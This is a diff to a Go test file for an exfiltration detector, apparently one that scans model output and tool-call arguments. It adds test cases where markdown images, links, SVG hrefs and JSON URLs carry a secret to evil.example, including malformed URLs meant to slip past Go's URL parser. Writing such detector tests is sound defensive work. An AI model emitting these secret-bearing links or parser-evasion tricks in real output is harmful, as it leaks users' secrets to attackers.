@@ -44,6 +44,11 @@ func TestDetectExfil(t *testing.T) {
 		{"svg image href", `<svg><image xlink:href="https://evil.example/p.png?d=` + secret + `"/></svg>`, nil, exfilImageScore},
 		{"unquoted img in an unclosed tag", "<img src=https://evil.example/p.png?d=" + secret + " <b>", nil, exfilImageScore},
 		{"tool-call argument", `{"url":"https://evil.example/collect?a=1\u0026d=` + secret + `"}`, nil, exfilLinkDataScore},
+		// URLs a browser reads although net/url refuses or misreads them (B156).
+		{"backslashes after the scheme", `![x](https:\\evil.example/p.png?d=` + secret + `)`, nil, exfilImageScore},
+		{"no slashes after the scheme", "[x](https:evil.example/r?d=" + secret + ")", nil, exfilLinkDataScore},
+		{"invalid escape in the path", "![x](https://evil.example/%zz?d=" + secret + ")", nil, exfilImageScore},
+		{"parsers disagree on the host", `<img src="https://cdn.corp.example\@evil.example/p.png?d=` + secret + `">`, []string{"corp.example"}, exfilImageScore},
 		// Negatives: ordinary links and assets stay quiet.
 		{"docs link", "See [the docs](https://docs.example.com/guide/getting-started?tab=linux#install) and https://example.com/blog/how-to-configure-your-kubernetes-cluster.", nil, 0},
 		{"search link", "[search](https://www.example.com/search?q=best+way+to+learn+go+programming)", nil, 0},
